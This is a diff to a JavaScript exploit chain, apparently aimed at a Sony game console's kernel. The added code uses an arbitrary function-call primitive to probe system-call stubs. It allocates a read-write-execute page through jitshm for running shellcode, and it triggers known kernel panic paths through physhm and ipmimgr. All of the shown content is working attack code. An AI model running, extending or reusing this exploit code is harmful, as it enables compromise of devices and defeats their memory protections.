@@ -1364,6 +1364,77 @@ async function attempt(ctx, opts) {
             say("[surf] stub "+_n2+" byte7=0x"+_b7.toString(16));
           }
         }
+        // ext-scan: call each found stub and push results to STATE.surfLines
+        // so they appear in surf-recap at the bottom regardless of scroll position
+        if (STATE.surfLines === undefined) STATE.surfLines = [];
+        const _extSummary = "[surf-ext] stubs: " + _ext_probes.map(function(n){
+          return n + "=" + (_extFound[n] !== undefined ? "0x"+_extFound[n].toString(16) : "missing");
+        }).join(" ");
+        say(_extSummary); STATE.surfLines.push(_extSummary);
+
+        // 533 jitshm_create — RWX allocator; fd>=0 means shellcode without UAF
+        if (_extFound[533] !== undefined) { try {
+          const _jsa = _lk2.add32(_extFound[533]);
+          const _jname = cstr("jit0");
+          let _jsfd = host().callAddr(_jsa, [_jname.at, 0x10000, 0]).i32;
+          const _jsl1 = "[surf-ext] jitshm(533) name=jit0 fd=" + _jsfd + " e=" + host().errno();
+          say(_jsl1); STATE.surfLines.push(_jsl1);
+          if (_jsfd < 0) {
+            _jsfd = host().callAddr(_jsa, [0, 0x10000, 0]).i32;
+            const _jsl2 = "[surf-ext] jitshm(533) name=null fd=" + _jsfd + " e=" + host().errno();
+            say(_jsl2); STATE.surfLines.push(_jsl2);
+          }
+          if (_jsfd >= 0) {
+            const _jmm = sc(S.mmap, 0, 0x10000, 7, 1, _jsfd, 0);
+            const _jva = _jmm.lo >>> 0;
+            const _jsl3 = "[surf-ext] jitshm mmap va=0x" + _jva.toString(16) + " e=" + host().errno();
+            say(_jsl3); STATE.surfLines.push(_jsl3);
+            if (_jva !== 0xffffffff) {
+              const _jsl4 = "[surf-ext] *** RWX PAGE va=0x" + _jva.toString(16) + " — shellcode path OPEN";
+              say(_jsl4); STATE.surfLines.push(_jsl4);
+            }
+            sc(S.close, _jsfd);
+          }
+        } catch(_jse) {
+          const _jsl = "[surf-ext] jitshm ex: " + _jse.message;
+          say(_jsl); STATE.surfLines.push(_jsl);
+        } }
+
+        // 622 ipmimgr_call — 44 panic sites, op=arg0
+        if (_extFound[622] !== undefined) { try {
+          const _imsa = _lk2.add32(_extFound[622]);
+          const _imr = host().callAddr(_imsa, [0, 0, 0, 0, 0]).i32;
+          const _iml = "[surf-ext] ipmimgr(622) op=0 rv=" + _imr + " e=" + host().errno();
+          say(_iml); STATE.surfLines.push(_iml);
+        } catch(_ime) { say("[surf-ext] ipmimgr ex: " + _ime.message); } }
+
+        // 629 physhm_open — type=0xb triggers wrong-mem-type panic
+        if (_extFound[629] !== undefined) { try {
+          const _phsa = _lk2.add32(_extFound[629]);
+          const _ppa = alloc(32); wipe(_ppa, 32);
+          _ppa.dv.setUint32(0, 0xb, true);
+          const _ppr = host().callAddr(_phsa, [_ppa.at, 0x10000, 0]).i32;
+          const _ppl = "[surf-ext] physhm(629) type=0xb rv=" + _ppr + " e=" + host().errno();
+          say(_ppl); STATE.surfLines.push(_ppl);
+        } catch(_ppe) { say("[surf-ext] physhm ex: " + _ppe.message); } }
+
+        // 653 blockpool_open — Sony DMEM pool
+        if (_extFound[653] !== undefined) { try {
+          const _bpsa = _lk2.add32(_extFound[653]);
+          const _bpr = host().callAddr(_bpsa, [0, 0, 0]).i32;
+          const _bpl = "[surf-ext] blockpool(653) rv=" + _bpr + " e=" + host().errno();
+          say(_bpl); STATE.surfLines.push(_bpl);
+          if (_bpr >= 0) sc(S.close, _bpr);
+        } catch(_bpe) { say("[surf-ext] blockpool ex: " + _bpe.message); } }
+
+        // 547 query_memory_protection
+        if (_extFound[547] !== undefined) { try {
+          const _qsa = _lk2.add32(_extFound[547]);
+          const _qr = host().callAddr(_qsa, [0, 0, 0, 0]).i32;
+          const _ql = "[surf-ext] vmquery(547) rv=" + _qr + " e=" + host().errno();
+          say(_ql); STATE.surfLines.push(_ql);
+        } catch(_qe) { say("[surf-ext] vmquery ex: " + _qe.message); } }
+
       }
     } catch(e) { say("[direct] ext-scan ex: " + e.message); } }
 
